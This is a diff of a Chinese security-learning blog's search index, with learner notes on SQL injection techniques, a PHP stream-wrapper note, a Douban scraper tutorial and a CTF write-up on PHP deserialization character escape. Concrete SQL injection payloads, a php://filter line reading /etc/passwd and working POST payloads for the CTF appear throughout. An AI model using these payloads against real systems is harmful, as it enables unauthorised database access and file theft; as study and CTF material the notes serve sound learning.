+以上一直查询到3列才显示结果，说明查询的列数是3列。注意：第一个查询结果无效，比如select 1，2，3 只会显示2，3结果。四.使注入命令的执行结果能正常显示
+在注入后系统只会显示union查询的前一个查询的结果，所以要使前一个查询无效，让前一个查询的结果为空，一般把前一个查询的id设为一个不存在的id（0，-1等）。
 
+
+只执行了union前一个id&#x3D;’1’的查询的结果，而不后面的查询结果。
+
+
+让id&#x3D;-1,使前一个查询无效，让前一个查询的结果为空，就能正常显示注入命令的执行结果。
+五.union注入的更多用法1.union中常用的数据库，表，列
+数据库：information_schema
+表：tables(在information_schema数据库中)
+表：columns(在information_schema数据库中)
+列：table_schema（当前数据库名,在tables和columns中都有）
+列：table_name（表名,在tables和columns中都有）
+列：column_name（列名,在columns中）
+
+2.group_concat函数一次性查询多个数据
+
+使用group_concat函数后可一次性查询多个数据
+
+
+多列数据用组合查询
+
+3.查询列名例子
+
+知道列名后，便可查询列的数据了
+
+以上是字符型sql的union注入的用法，数字型sql注入的用法与字符型sql注入的用法相同，只需把id后的引号或括号去掉即可。六.extractvalue注入适用场景
+无显示结果：SQL语句查询结果无法直接显示在页面上。此时页面可能只返回“操作成功”或“失败”，但不显示数据库中的具体数据
+报错显示：目标网站的数据库错误信息（如MySQL错误）会直接显示在网页上。这是EXTRACTVALUE注入成功的关键前提。（同时满足1和2才适用）
+
+基本格式?id=-1&#x27; union select 1,2,extractvalue(1,concat(0x7e,要查询的内容))--+
+例子：- 查询表名
+- 查询列名
+substring函数系统默认只显示32个字符，是使用substring函数后可以精准查询每段字符基本格式select substring(字符串,起始位置（从1开始计数）,长度)select substring(&#x27;134abc5324&#x27;,1,6)# 134abc
+使用前
+使用后
+七.updatexml注入应用场景
+1.与extractvalue注入相同2. 在extractvalue被过滤或拦截时，可用updatexml注入
+基本格式
+?id&#x3D;-1’ union select 1,2,updatexml(1,concat(0x7e,要查询的内容),3)–+updatexml与extractvalue不同的是，后者只需两个参数（把第一个无效查询结果占掉，第二个输入想要的查询结果），而updatexml需三个参数（两个无效的查询结果把想要的查询结果包裹起来）
+例子：
+八.floor报错注入适用条件与extractvalue注入和updatexml注入相同，三个注入哪个被过滤或拦截，就用另外两个注入方法。实例
+
+1.查询少量数据时可以用group_concat函数查询多个数据,当查询的数据量较大时,使用concat加limit0,1 一组一组查询2.rand()里面一般0或4,作用是随机生成0-1之间的小数3.concat_ws(‘分隔符’,’字符串1’,’字符串2’,’字符串3…’)作用是将多个字符串用分隔符连接起来4.floor()作用是取整，将小数部分去掉，只保留整数部分
+九.布尔盲注适用场景
+网站没有报错信息和查询结果，只返回成功或失败的信息，无法直接查询数据库中的数据。
+实例
+
+以上页面只返回真或假的信息，只能一个一个试，试出所需信息每个字符对应的asc码值，再用chr()函数转换为字符。
+substr函数可以精确查询每个字符
+利用二分法和python脚本可以快速查询出所需信息
+
+十.时间盲注适用场景与布尔盲注相同所用函数- sleep()函数
+sleep()函数的作用是使查询语句执行时间延迟，延迟时间可以设置为1秒以上，根据延迟时间的长短，判断查询语句是否成功。
+
+- if()函数
+if(条件,条件为true时返回值,条件为false时返回值)
+
+实例
+
+由页面延迟了3秒，推断出字符的asc码值为115，即s
 ]]></content>
       <tags>
-        <tag>linux</tag>
+        <tag>MySQL</tag>
       </tags>
   </entry>
   <entry>
-    <title>markdown语法</title>
-    <url>/2026/03/28/markdown%E8%AF%AD%E6%B3%95/</url>
-    <content><![CDATA[一.Markdown标题语法要创建标题，请在单词或短语前面添加井号 (#) 。# 的数量代表了标题的级别。
-#一级标题##二级标题###三级标题####四级标题
-二.Markdownd段落语法创建段落，要使用空白行将一行或多行文本进行分隔。
-段落a
-段落b
-段落c
+    <title>python爬虫</title>
+    <url>/2026/03/24/python%E7%88%AC%E8%99%AB/</url>
+    <content><![CDATA[一. 爬虫的基本原理工作流程
+发送请求：向目标网站发送HTTP请求
+获取响应：接收网站返回的HTML、JSON等数据
+解析数据：提取有用的信息
+存储数据：将提取的数据保存到本地或数据库
+持续爬取：根据需要继续爬取下一个页面
 
-注意：（不要用空格或制表符（ tabs）缩进段落。）三.Markdown的换行语法在一行的末尾添加两个或多个空格，然后按回车键,即可创建一个换行。（为了兼容性，可以在行尾添加“结尾空格”或 HTML 的 &lt;br&gt; 标签来实现换行。）
+二. HTTP协议基础
+请求方法：GET（获取资源）、POST（提交数据）、PUT（更新资源）、DELETE（删除资源）等
+请求头：包含User-Agent、Cookie、Referer等信息
+响应状态码：200（成功）、404（未找到）、403（禁止访问）、500（服务器错误）等
 
-四.Markdown的强调语法粗体
+三. 常用的Python爬虫库1.requests - 发送HTTP请求import requestsurl = &quot;https://www.example.com&quot;headers = &#123;    &quot;User-Agent&quot;: &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36&quot;&#125;response = requests.get(url, headers=headers)print(response.status_code)print(response.text)
 
+2.BeautifulSoup - 解析HTMLfrom bs4 import BeautifulSouphtml = response.textsoup = BeautifulSoup(html, &quot;html.parser&quot;)# 查找元素title = soup.find(&quot;title&quot;).textlinks = soup.find_all(&quot;a&quot;)for link in links:    print(link.get(&quot;href&quot;))
+3. re - 正则表达式import requestsimport reurl = &quot;https://read.douban.com/charts/science_fiction?dcs=charts&amp;dcm=ranking-nav&quot;headers= &#123;&#x27;User-Agent&#x27;:&#x27;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0&#x27;&#125;rest = requests.get(url,headers=headers)rest.encoding=&quot;utf-8&quot;text=rest.text#print(text)obj = re.compile(r&#x27;&lt;div class=&quot;title&quot;&gt;(?P&lt;title&gt;.*?)&lt;/div&gt;&#x27;                 r&#x27;&lt;div class=&quot;author&quot;&gt;&lt;a href=&quot;/author/(.*?)/&quot;&gt;(?P&lt;author&gt;.*?)&lt;/a&gt;&lt;/div&gt;&lt;div&#x27;,re.S)result = obj.finditer(text)for item in result:    t=item.group(&#x27;title&#x27;)    a=item.group(&#x27;author&#x27;)    print(f&quot;作者 : &#123;a&#125; ; 书名 : &#123;t&#125;&quot;)     
 
-语法
-文本
-预览
+四. 爬虫的基本流程1 分析目标网站
+了解网站结构和数据加载方式
+检查robots.txt文件，了解网站的爬取规则
+分析网页源代码，确定数据提取方式
 
+2 编写爬虫代码
+发送HTTP请求获取页面内容
+解析页面，提取有用信息
+处理反爬虫机制
+存储爬取的数据
 
+3 测试和优化
+测试爬虫的稳定性和效率
+优化爬取策略，避免被封IP
+处理异常情况，提高爬虫的健壮性
 
-**  **
-**粗体**字符
-粗体字符
+五. 反爬虫机制及应对策略
+IP限制：使用代理IP、降低请求频率（待学）
+User-Agent检测：使用真实的浏览器User-Agent
+Cookie验证：模拟登录，保持会话（待学）
+验证码：使用OCR技术或人工识别（待学）
 
-
-__  __（不建议）
-__粗体__字符
-粗体字符
-
-
-斜体
-
-
-语法
-文本
-预览
-
-
-
-*  *
-*斜体*字符
-斜体字符
-
-
-_  _（不建议）
-_斜体_字符
-斜体字符
+六. 实例代码 - 爬取豆瓣读书作者与其作品import requestsimport  refrom bs4 import BeautifulSoupurl =&quot;https://read.douban.com/charts/mystery_fiction?dcs=charts&amp;dcm=ranking-nav&quot; header=&#123;&#x27;User-Agent&#x27;:&#x27;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0&#x27;&#125;rest = requests.get(url,headers=header)rest.encoding=&quot;utf-8&quot;text=rest.textsouce = BeautifulSoup(text,&#x27;html.parser&#x27;)li = souce.find_all(&quot;li&quot;)f=open(&quot;豆瓣.txt&quot;,mode=&quot;w&quot;,encoding=&quot;utf-8&quot;)for a in li:    name=a.find(&quot;div&quot;,attrs=&#123;&quot;class&quot;:&quot;title&quot;&#125;)    div=a.find(&quot;a&quot;)    if div!=None:        h=div.get(&quot;href&quot;)        na=div.text        url2=&quot;https://read.douban.com&quot;        url3=url2+h        rest2=requests.get(url3,headers=header)        rest2.encoding=&quot;utf-8&quot;        souce2 = BeautifulSoup(rest2.text,&#x27;html.parser&#x27;)        gz=souce2.find(&quot;div&quot;,attrs=&#123;&quot;class&quot;:&quot;followed-number&quot;&#125;)        gz=gz.text        zp=souce2.find(&quot;div&quot;,attrs=&#123;&quot;class&quot;:&quot;title&quot;&#125;)        zp_text=zp.find(&quot;a&quot;).text        zp_link=zp.find(&quot;a&quot;).get(&quot;href&quot;)        print(&quot;作者:&quot;+na+&quot;  &quot;+&quot;关注:&quot;+gz+&quot;  &quot;)        print(&quot;作品:&quot;+zp_text+&quot;  &quot;+&quot;作品链接:&quot;+zp_link)        f.write(&quot;作者:&quot;+na+&quot;  &quot;+&quot;关注:&quot;+gz+&quot;  &quot;+&quot;\n&quot;+&quot;作品:&quot;+zp_text+&quot;  &quot;+&quot;作品链接:&quot;+zp_link+&quot;\n&quot;)f.close()
 
 
-粗体加斜体
-
-
-语法
-文本
-预览
-
-
-
-***  ***
-***粗斜***字符
-粗斜字符
-
-
-___  ___
-___粗斜___字符
-粗斜字符
-
-
-五.Markdown引用语法要创建块引用，请在段落前添加一个 &gt; 符号。
-这是一个块引用
-块引用可以包含多个段落，每个段落前都需要添加 &gt; 符号。
-
-嵌套块引用
-这是一个块引用
-
-这是一个嵌套的块引用
-
-这是一个更深层的嵌套块引用
-
-
-
-六.Markdown列表语法无序列表要创建无序列表，请在每个列表项前添加破折号 (-)、星号 (*) 或加号 (+) 。
-
-
-列表项 1
-列表项 2
-列表项 3
-
-
-有序列表要创建有序列表，请在每个列表项前添加数字和一个英文句点。
-
-第一个列表项
-第二个列表项
-第三个列表项
-
-
-嵌套列表
-
-第一个列表项
-嵌套的无序列表项
-嵌套的无序列表项
-
-
-第二个列表项
-嵌套的有序列表项
-嵌套的有序列表项
-
-
-
-
-七.Markdown代码语法行内代码要将单词或短语表示为代码，请将其包裹在反引号 (`) 中。
-
-这是 行内代码 示例
-代码块要创建代码块，请将代码块的每一行都缩进至少四个空格或一个制表符。
-function hello() &#123;    console.log(&quot;Hello, Markdown!&quot;);&#125;
-
-或者可以使用三个反引号 (```) 来创建代码块，这是更常用的方法：
-function hello() &#123;    console.log(&quot;Hello, Markdown!&quot;);&#125;
-
-八.Markdown分隔线语法要创建分隔线，请在单独一行上使用三个或更多的星号 (***)、破折号 (---) 或下划线 (___) ，并且不能包含其他内容。
-
-
-
-
-
-九.Markdown链接语法基本链接要创建链接，请使用方括号 [] 包裹链接文本，后面跟着圆括号 () 包裹链接地址。
-[文本](网址)
-百度
-
-带标题的链接还可以在链接地址后面添加可选的标题，用引号包裹。
-[文本](网址 “标题”)
-百度
-
-引用样式链接引用样式链接由两部分组成：
-&gt;[文本1](网址1 “标题1”)&gt;[文本2](网址2 “标题2”)
-百度Google
-
-十.Markdown图片语法基本图片要添加图片，请使用感叹号 (!)，后跟方括号 [] 包裹替代文本，然后是圆括号 () 包裹图片链接。
-![示例图片](图片地址)
-带标题的图片您还可以在图片链接后面添加可选的标题，用引号包裹。
-
-![示例图片](图片地址 “图片标题”)
-引用样式图片与链接类似，图片也可以使用引用样式：
-
-![示例图片](图片地址 “图片标题”)
-十一.Markdown转义字符语法要显示原本用于格式化 Markdown 文档的特殊字符，请在字符前添加反斜杠 (\)。
-* 这不是斜体文本 *# 这不是标题[ 这不是链接开始
 ]]></content>
       <tags>
-        <tag>markdown</tag>
+        <tag>python</tag>
       </tags>
   </entry>
   <entry>
@@ -3223,217 +3437,80 @@ empty($obj-&gt;publicProp)
       </tags>
   </entry>
   <entry>
-    <title>php伪协议</title>
-    <url>/2026/05/05/php%E4%BC%AA%E5%8D%8F%E8%AE%AE/</url>
-    <content><![CDATA[php伪协议的作用
-PHP 内置了多种 流封装器（Stream Wrappers），用于处理不同的输入&#x2F;输出方式。它们像“协议”一样，允许你用 协议名:&#x2F;&#x2F; 的格式访问各种数据源。
-
-常见的php伪协议
-
-
-伪协议
-作用
-
-
-
-file://
-访问本地文件系统（默认）
-
-
-http:// &#x2F; https://
-访问 HTTP 网络资源
-
-
-php://input
-读取原始 POST 数据（常用于 getshell）
-
-
-php://filter
-对本地文件进行读&#x2F;写时应用过滤器
-
-
-php://stdin &#x2F; php://stdout
-标准输入&#x2F;输出流
-
-
-data://
-将 base64 或纯文本当作文件处理
-
-
-zip:// &#x2F; phar://
-访问压缩包内的文件
-
-
-?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;index.php的结构php://filter/convert.base64-encode/resource=index.php│            │                       │└─主协议     └─过滤器                 └─目标资源（要读取的文件）
-
-php:&#x2F;&#x2F;filter：固定协议头。
-
-convert.base64-encode：过滤器，告诉 PHP 在读取文件内容后，对数据进行 base64_encode() 编码。
-
-resource&#x3D;index.php：目标文件，即要读取的原始文件路径。
-
-
-base64 编码的作用
-如果不加过滤器，当 include 或 require 包含一个 PHP 文件时，PHP 会 直接执行该文件中的 PHP 代码，而不是返回源代码。例如 include(‘index.php’) 会运行 index.php 里的逻辑，无法看到其中的 PHP 标签内的内容。而 php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode 会把 文件原始内容（包括  标签）视为字符串，进行 base64 编码后再交给 include。由于 base64 编码后的内容不包含 &lt;?php 标签，PHP 不会执行它，只会输出编码后的字符串。收到该字符串后手动解码，就可以得到完整的源码。
-
-使用场景
-本地文件包含（LFI）漏洞的利用
-
-
-目标存在 include($_GET[‘page’]) 或 file_get_contents($_GET[‘file’]) 等函数。
-
-想读取源码（而不是执行），就用 php:&#x2F;&#x2F;filter。
-
-如果想执行任意 PHP 代码，可以用 php:&#x2F;&#x2F;input、data:&#x2F;&#x2F;、phar:&#x2F;&#x2F; 等。
-
-
-
-绕过文件扩展名限制
-
-
-有些程序会自动拼接后缀（如 .php），php:&#x2F;&#x2F;filter 不受后缀影响（因为过滤器本身不依赖扩展名）。
-
-例如：?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;..&#x2F;..&#x2F;..&#x2F;etc&#x2F;passwd 可以直接读取 &#x2F;etc&#x2F;passwd。
-
-
-
-多过滤器链式处理
-
-
-可以叠加多个过滤器，例如：php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode|convert.base64-decode&#x2F;resource&#x3D;index.php（先编码再解码，最后得到原始内容，有时用于绕过 WAF）
-
+    <title>sql注入二</title>
+    <url>/2026/04/22/sql%E6%B3%A8%E5%85%A5%E4%BA%8C/</url>
+    <content><![CDATA[一.Post注入步骤1. 一开始先用admin万能账号与and或任意字符与or判断闭合方式和注点2. 账号和密码之间的post数据用&amp;连接起来，且都必填，如果有submit传输，则要连接submit的值3. 之后在账号或密码中注入sql语句，方式与之前字符型注入相同4. post注入一般是报错注入或盲注实例
+二.Uagent请求头注入适用场景
+网站后台用check_input函数对账号和密码进行过滤，以字符的形式入数据库，而不是以命令的形式进行查询，导致无法注入sql语句。同时uagent请求头未被过滤或拦截。
+步骤1. 用burpuite抓包，找到请求包2. 修改请求包的headers部分的uagent请求头3. 发送请求包，查看响应结果4.一般为报错注入实例
+三.Refer请求头注入与Uagent请求头注入相同适用场景
+网站后台用check_input函数对账号和密码进行过滤，以字符的形式入数据库，而不是以命令的形式进行查询，导致无法注入sql语句。同时refer请求头未被过滤或拦截。
+步骤1. 用burpuite抓包，找到请求包2. 修改请求包的headers部分的refer请求头3. 发送请求包，查看响应结果4.一般为报错注入四.cookie注入适用场景
+网站后台用check_input函数对账号和密码进行过滤，以字符的形式入数据库，而不是以命令的形式进行查询，导致无法注入sql语句。同时cookie未被过滤或拦截。
+步骤1. 用burpuite抓包，找到请求包2. 修改请求包的headers部分的cookie3. 发送请求包，查看响应结果4.一般为报错注入实例
 ]]></content>
-      <tags>
-        <tag>php伪协议</tag>
-      </tags>
   </entry>
   <entry>
-    <title>python爬虫</title>
-    <url>/2026/03/24/python%E7%88%AC%E8%99%AB/</url>
-    <content><![CDATA[一. 爬虫的基本原理工作流程
-发送请求：向目标网站发送HTTP请求
-获取响应：接收网站返回的HTML、JSON等数据
-解析数据：提取有用的信息
-存储数据：将提取的数据保存到本地或数据库
-持续爬取：根据需要继续爬取下一个页面
+    <title>[安洵杯 2019] easy_serialize_php 反序列化字符逃逸</title>
+    <url>/2026/05/17/%E5%AE%89%E6%B4%B5%E6%9D%AF-2019-easy-serialize-php-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E5%AD%97%E7%AC%A6%E9%80%83%E9%80%B8/</url>
+    <content><![CDATA[1 题目描述打开题目页面，只有一个 “source_code” 链接，点击可以看到源代码。
+2 代码审计访问 ?f=highlight_file 获取源代码：
+&lt;?php$function = @$_GET[&#x27;f&#x27;];function filter($img)&#123;    $filter_arr = array(&#x27;php&#x27;, &#x27;flag&#x27;, &#x27;php5&#x27;, &#x27;php4&#x27;, &#x27;fl1g&#x27;);    $filter = &#x27;/&#x27;.implode(&#x27;|&#x27;, $filter_arr).&#x27;/i&#x27;;    return preg_replace($filter, &#x27;&#x27;, $img);&#125;if($_SESSION)&#123;    unset($_SESSION);&#125;$_SESSION[&quot;user&quot;] = &#x27;guest&#x27;;$_SESSION[&#x27;function&#x27;] = $function;extract($_POST);  // 变量覆盖漏洞！if(!$_GET[&#x27;img_path&#x27;])&#123;    $_SESSION[&#x27;img&#x27;] = base64_encode(&#x27;guest_img.png&#x27;);&#125;else&#123;    $_SESSION[&#x27;img&#x27;] = sha1(base64_encode($_GET[&#x27;img_path&#x27;]));&#125;$serialize_info = filter(serialize($_SESSION));if($function == &#x27;highlight_file&#x27;)&#123;    highlight_file(&#x27;index.php&#x27;);&#125;else if($function == &#x27;phpinfo&#x27;)&#123;    eval(&#x27;phpinfo();&#x27;); //maybe you can find something in here!&#125;else if($function == &#x27;show_image&#x27;)&#123;    $userinfo = unserialize($serialize_info);    echo file_get_contents(base64_decode($userinfo[&#x27;img&#x27;]));&#125;?&gt;
 
-二. HTTP协议基础
-请求方法：GET（获取资源）、POST（提交数据）、PUT（更新资源）、DELETE（删除资源）等
-请求头：包含User-Agent、Cookie、Referer等信息
-响应状态码：200（成功）、404（未找到）、403（禁止访问）、500（服务器错误）等
+关键函数分析1. filter() 过滤函数
+过滤关键字：php、flag、php5、php4、fl1g，使用 preg_replace 将它们替换为空字符串。
+2. extract($_POST) 变量覆盖
+extract() 函数将 POST 数组中的键值对提取为 PHP 变量，这意味着可以通过 POST 覆盖前面的 $_SESSION[&#39;user&#39;]、$_SESSION[&#39;function&#39;]变量。
+3. show_image 功能
+当 $function == &#39;show_image&#39; 时，会反序列化经过 filter 处理的 session 数据，然后读取 $userinfo[&#39;img&#39;] base64 解码后的文件路径。
+3 信息收集 — phpinfo访问 ?f=phpinfo，在 phpinfo 页面中发现关键信息：
 
-三. 常用的Python爬虫库1.requests - 发送HTTP请求import requestsurl = &quot;https://www.example.com&quot;headers = &#123;    &quot;User-Agent&quot;: &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36&quot;&#125;response = requests.get(url, headers=headers)print(response.status_code)print(response.text)
+auto_append_file: d0g3_f1ag.php — 存在可疑 PHP 文件
+FLAG: not_flag — 不是真正的 flag
 
-2.BeautifulSoup - 解析HTMLfrom bs4 import BeautifulSouphtml = response.textsoup = BeautifulSoup(html, &quot;html.parser&quot;)# 查找元素title = soup.find(&quot;title&quot;).textlinks = soup.find_all(&quot;a&quot;)for link in links:    print(link.get(&quot;href&quot;))
-3. re - 正则表达式import requestsimport reurl = &quot;https://read.douban.com/charts/science_fiction?dcs=charts&amp;dcm=ranking-nav&quot;headers= &#123;&#x27;User-Agent&#x27;:&#x27;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0&#x27;&#125;rest = requests.get(url,headers=headers)rest.encoding=&quot;utf-8&quot;text=rest.text#print(text)obj = re.compile(r&#x27;&lt;div class=&quot;title&quot;&gt;(?P&lt;title&gt;.*?)&lt;/div&gt;&#x27;                 r&#x27;&lt;div class=&quot;author&quot;&gt;&lt;a href=&quot;/author/(.*?)/&quot;&gt;(?P&lt;author&gt;.*?)&lt;/a&gt;&lt;/div&gt;&lt;div&#x27;,re.S)result = obj.finditer(text)for item in result:    t=item.group(&#x27;title&#x27;)    a=item.group(&#x27;author&#x27;)    print(f&quot;作者 : &#123;a&#125; ; 书名 : &#123;t&#125;&quot;)     
+由此可知 flag 很可能就在 d0g3_f1ag.php 文件中。
+4 反序列化字符逃逸原理核心漏洞点filter() 函数会对 serialize($_SESSION) 的序列化字符串进行关键字过滤，而过滤后的字符串会被 unserialize() 反序列化。
+当 filter 删除了序列化字符串中的字符，但长度标识（s:N）没有相应更新时，就会导致反序列化解析错位，从而实现字符逃逸。
+三种 POST 方式实现逃逸参考文章中给出了三种 POST 传参方式，均可以实现字符逃逸，可对比学习规律：
+方法一：利用键名 flagflag
+_SESSION[flagflag]=&quot;;s:3:&quot;aaa&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;&#125;&quot;
+序列化后：a:1:{s:8:&quot;flagflag&quot;;s:51:&quot;&quot;;s:3:&quot;aaa&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;}&quot;}&quot;，filter 删除两个 “flag” 后键名变为空，s:8 向后吞并，注入的 img 键值对被解析。
+方法二：利用键名 flagphp
+_SESSION[flagphp]=;s:3:&quot;aaa&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;&#125;&quot;
+filter 删除 “php,flag” 后键名变化，同样造成逃逸。
+5 构造 Payload 获取 Flag第一步：读取 d0g3_f1ag.phpd0g3_f1ag.php 的 base64 编码：
+d0g3_f1ag.php -&gt; base64_encode = ZDBnM19mMWFnLnBocA==
 
-四. 爬虫的基本流程1 分析目标网站
-了解网站结构和数据加载方式
-检查robots.txt文件，了解网站的爬取规则
-分析网页源代码，确定数据提取方式
+构造 payload，利用 extract($_POST) 覆盖 $_SESSION[&#39;user&#39;]、$_SESSION[&#39;function&#39;]变量和使后面的 $_SESSION[&#39;img&#39;]变量逃逸：
+通过字符逃逸，原本代码中设置的 img 值（guest_img.png 的 base64或sha1(base64_encode($_GET[&#39;img_path&#39;]))）被忽略，注入的 ZDBnM19mMWFnLnBocA== 成为了 img 的值。
+发送请求：
+GET /index.php?f=show_imagePOST: _SESSION[flagphp] =;s:3:&quot;666&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;&#125;
 
-2 编写爬虫代码
-发送HTTP请求获取页面内容
-解析页面，提取有用信息
-处理反爬虫机制
-存储爬取的数据
+查看返回结果页面源代码：
+&lt;?php$flag = &#x27;flag in /d0g3_fllllllag&#x27;;?&gt;
 
-3 测试和优化
-测试爬虫的稳定性和效率
-优化爬取策略，避免被封IP
-处理异常情况，提高爬虫的健壮性
+成功读取到 d0g3_f1ag.php 文件！其中提示 flag 在 /d0g3_fllllllag 文件中。
+第二步：读取 &#x2F;d0g3_fllllllag 获取 Flag/d0g3_fllllllag 的 base64 编码：
+/d0g3_fllllllag -&gt; base64_encode = L2QwZzNfZmxsbGxsbGFn
 
-五. 反爬虫机制及应对策略
-IP限制：使用代理IP、降低请求频率（待学）
-User-Agent检测：使用真实的浏览器User-Agent
-Cookie验证：模拟登录，保持会话（待学）
-验证码：使用OCR技术或人工识别（待学）
+构造相同结构的 payload，只替换 base64 字符串：
+GET /index.php?f=show_imagePOST: _SESSION[flagphp] =;s:3:&quot;666&quot;;s:3:&quot;img&quot;;s:20:&quot;L2QwZzNfZmxsbGxsbGFn&quot;;&#125;
 
-六. 实例代码 - 爬取豆瓣读书作者与其作品import requestsimport  refrom bs4 import BeautifulSoupurl =&quot;https://read.douban.com/charts/mystery_fiction?dcs=charts&amp;dcm=ranking-nav&quot; header=&#123;&#x27;User-Agent&#x27;:&#x27;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0&#x27;&#125;rest = requests.get(url,headers=header)rest.encoding=&quot;utf-8&quot;text=rest.textsouce = BeautifulSoup(text,&#x27;html.parser&#x27;)li = souce.find_all(&quot;li&quot;)f=open(&quot;豆瓣.txt&quot;,mode=&quot;w&quot;,encoding=&quot;utf-8&quot;)for a in li:    name=a.find(&quot;div&quot;,attrs=&#123;&quot;class&quot;:&quot;title&quot;&#125;)    div=a.find(&quot;a&quot;)    if div!=None:        h=div.get(&quot;href&quot;)        na=div.text        url2=&quot;https://read.douban.com&quot;        url3=url2+h        rest2=requests.get(url3,headers=header)        rest2.encoding=&quot;utf-8&quot;        souce2 = BeautifulSoup(rest2.text,&#x27;html.parser&#x27;)        gz=souce2.find(&quot;div&quot;,attrs=&#123;&quot;class&quot;:&quot;followed-number&quot;&#125;)        gz=gz.text        zp=souce2.find(&quot;div&quot;,attrs=&#123;&quot;class&quot;:&quot;title&quot;&#125;)        zp_text=zp.find(&quot;a&quot;).text        zp_link=zp.find(&quot;a&quot;).get(&quot;href&quot;)        print(&quot;作者:&quot;+na+&quot;  &quot;+&quot;关注:&quot;+gz+&quot;  &quot;)        print(&quot;作品:&quot;+zp_text+&quot;  &quot;+&quot;作品链接:&quot;+zp_link)        f.write(&quot;作者:&quot;+na+&quot;  &quot;+&quot;关注:&quot;+gz+&quot;  &quot;+&quot;\n&quot;+&quot;作品:&quot;+zp_text+&quot;  &quot;+&quot;作品链接:&quot;+zp_link+&quot;\n&quot;)f.close()
+最终获取 flag：
+6 知识点总结
+extract() 变量覆盖 — 通过 POST 数据覆盖 $_SESSION、$function、$_GET 等变量
+反序列化字符逃逸 — 利用 filter 删除关键字导致的序列化字符串长度与内容不匹配，实现反序列化注入
+PHP 反序列化容错性 — PHP 反序列化时能自动跳过无效字符继续解析，这为注入提供了可能
 
+字符逃逸的通用思路当序列化字符串经过替换&#x2F;过滤操作后，长度发生变化时：
+
+替换后变短(本题)：利用长度标识 &gt; 实际内容，向后吞并其他字段
+替换后变长：利用转义字符导致闭合提前
 
 ]]></content>
       <tags>
-        <tag>python</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>sql注入一</title>
-    <url>/2026/04/11/sql%E6%B3%A8%E5%85%A5/</url>
-    <content><![CDATA[一.判断数字型和字符型sql注入
-在表单数据后添加 and 1&#x3D;1&#x2F;1&#x3D;2&#x2F;3-1如果无论1&#x3D;1或1&#x3D;2都能正常登录，说明是字符型sql注入，否则是数字型sql注入。
-
-以上两个1&#x3D;1和1&#x3D;2都能正常登录，说明是字符型sql注入二.查找注点
-在字符型注入表单数据前面或后面加上’ ,” ,’) ,”) 查看引号的包裹方式
-
-三.判断查询的列数
-因为union合并的两个查询语句列数必须相同，所以必须查询系统表的列数，然后使注入的sql语句列数与系统表的列数相同。先从大到小以二分法试，直到试对。
-查询的函数为group by h和 order by (推荐用group by,更不容易被防火墙拦截)
-以上一直查询到3列才显示结果，说明查询的列数是3列。注意：第一个查询结果无效，比如select 1，2，3 只会显示2，3结果。四.使注入命令的执行结果能正常显示
-在注入后系统只会显示union查询的前一个查询的结果，所以要使前一个查询无效，让前一个查询的结果为空，一般把前一个查询的id设为一个不存在的id（0，-1等）。
-
-
-只执行了union前一个id&#x3D;’1’的查询的结果，而不后面的查询结果。
-
-
-让id&#x3D;-1,使前一个查询无效，让前一个查询的结果为空，就能正常显示注入命令的执行结果。
-五.union注入的更多用法1.union中常用的数据库，表，列
-数据库：information_schema
-表：tables(在information_schema数据库中)
-表：columns(在information_schema数据库中)
-列：table_schema（当前数据库名,在tables和columns中都有）
-列：table_name（表名,在tables和columns中都有）
-列：column_name（列名,在columns中）
-
-2.group_concat函数一次性查询多个数据
-
-使用group_concat函数后可一次性查询多个数据
-
-
-多列数据用组合查询
-
-3.查询列名例子
-
-知道列名后，便可查询列的数据了
-
-以上是字符型sql的union注入的用法，数字型sql注入的用法与字符型sql注入的用法相同，只需把id后的引号或括号去掉即可。六.extractvalue注入适用场景
-无显示结果：SQL语句查询结果无法直接显示在页面上。此时页面可能只返回“操作成功”或“失败”，但不显示数据库中的具体数据
-报错显示：目标网站的数据库错误信息（如MySQL错误）会直接显示在网页上。这是EXTRACTVALUE注入成功的关键前提。（同时满足1和2才适用）
-
-基本格式?id=-1&#x27; union select 1,2,extractvalue(1,concat(0x7e,要查询的内容))--+
-例子：- 查询表名
-- 查询列名
-substring函数系统默认只显示32个字符，是使用substring函数后可以精准查询每段字符基本格式select substring(字符串,起始位置（从1开始计数）,长度)select substring(&#x27;134abc5324&#x27;,1,6)# 134abc
-使用前
-使用后
-七.updatexml注入应用场景
-1.与extractvalue注入相同2. 在extractvalue被过滤或拦截时，可用updatexml注入
-基本格式
-?id&#x3D;-1’ union select 1,2,updatexml(1,concat(0x7e,要查询的内容),3)–+updatexml与extractvalue不同的是，后者只需两个参数（把第一个无效查询结果占掉，第二个输入想要的查询结果），而updatexml需三个参数（两个无效的查询结果把想要的查询结果包裹起来）
-例子：
-八.floor报错注入适用条件与extractvalue注入和updatexml注入相同，三个注入哪个被过滤或拦截，就用另外两个注入方法。实例
-
